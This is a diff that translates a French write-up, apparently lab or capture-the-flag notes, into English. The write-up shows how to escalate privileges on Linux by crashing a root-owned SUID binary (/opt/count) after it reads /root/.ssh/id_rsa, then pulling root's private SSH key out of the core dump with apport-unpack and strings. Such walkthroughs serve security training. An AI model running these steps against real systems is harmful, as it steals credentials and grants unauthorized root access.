@@ -2,87 +2,87 @@
 icon: id-card
 ---
 
-# SUID - dump mémoire (/opt/count) - Élévation de privilèges Linux
+# SUID - Memory Dump (/opt/count) - Linux Privilege Escalation
 
-Avec la commande suivante, nous recherchons si notre utilisateur **a des privilèges** SUID :
+Use the following command to look for SUID privileges available to our user:
 
 ```bash
 find / -perm -4000 2>/dev/null
 ```
 
-Nous trouvons un fichier rare situé à `/opt/count`, dont le propriétaire est `root`.
+We find a rare file located in `/opt/count`, owned by `root`.
 
 <figure><img src="../../.gitbook/assets/image (2319).png" alt=""><figcaption></figcaption></figure>
 
-En exécutant ce binaire, il nous demande de fournir un fichier, puis il nous liste le nombre total de caractères, de mots et de lignes. Ce script va lire le contenu du fichier et ensuite afficher ses propriétés.
+When this binary runs, it asks for a file, then prints the total number of characters, words, and lines. The script reads the file content and displays its properties.
 
 <figure><img src="../../.gitbook/assets/image (2320).png" alt="" width="563"><figcaption></figcaption></figure>
 
-### Core Dump Binaire
+### Core Dump Binary
 
-En examinant le code source, nous pouvons observer qu'un core dump est généré, stockant temporairement le contenu en cas d'erreur.
+By examining the source code, we can observe that a core dump is generated, temporarily storing the content in case of error.
 
 <figure><img src="../../.gitbook/assets/image (2321).png" alt=""><figcaption></figcaption></figure>
 
-Les erreurs sont enregistrées dans le répertoire `/var/crash`. Voici comment créer un core dump :
+Errors are saved in the `/var/crash` directory. Here's how to create a core dump:
 
-1.  **Entrer le nom du fichier ou du répertoire :**
+1.  **Enter file or directory name:**
 
     ```bash
     Enter source file/directory name: /root/.ssh/id_rsa
     ```
 
-    _(Clé SSH root)_
-2.  **Sauvegarder les résultats dans un fichier ?**
+    (SSH root key) 
+2.  **Save results in a file? **
 
     ```css
     Save results to a file? [y/N]: ^Z
     ```
 
-    _(Mettre en arrière-plan)_
-3.  **Obtenir le PID :**
+    (Background) 
+3.  **Get the PID:**
 
     ```bash
     ps
     ```
 
-    _(Copier le PID)_
-4.  **Tuer le processus :**
+    _(Copy the PID)_
+4.  **Kill the process:**
 
     ```bash
     kill -BUS 'PID'
     ```
-5.  **Relancer le binaire :**
+5.  **Relaunch the binary:**
 
     ```bash
     fg
     ```
-6.  **Vérifier le répertoire des core dumps :**
+6.  **Check core dumps directory:**
 
     ```bash
     ls -l /var/crash
     ```
 
-    _(Un nouveau fichier apparaît : `_opt_count.1000.crash`)_
+    (A new file appears: `_opt_count.1000.crash`) 
 
 <figure><img src="../../.gitbook/assets/image (2322).png" alt=""><figcaption></figcaption></figure>
 
-Nous avons maintenant un core dump en base64 contenant la clé SSH de root.
+We now have a base64 core dump containing the root SSH key.
 
 <figure><img src="../../.gitbook/assets/image (2323).png" alt=""><figcaption></figcaption></figure>
 
-### Apport-umpack
+### apport-unpack
 
-Pour extraire les informations, nous allons utiliser `apport-unpack` :
+To extract the information, we will use `apport-unpack`:
 
 ```bash
 apport-unpack /var/crash/_opt_count.1000.crash /tmp/ssh
 ```
 
-Ensuite, nous allons lister le contenu du fichier dans `/tmp/ssh/coredump` à l'aide de `strings` :
+Then we will list the contents of the file in `/tmp/ssh/coredump` using `strings`:
 
 <figure><img src="../../.gitbook/assets/image (2324).png" alt=""><figcaption></figcaption></figure>
 
-Nous trouvons ainsi la clé SSH root
+We find the SSH root key
 
 <figure><img src="../../.gitbook/assets/image (2325).png" alt=""><figcaption></figcaption></figure>
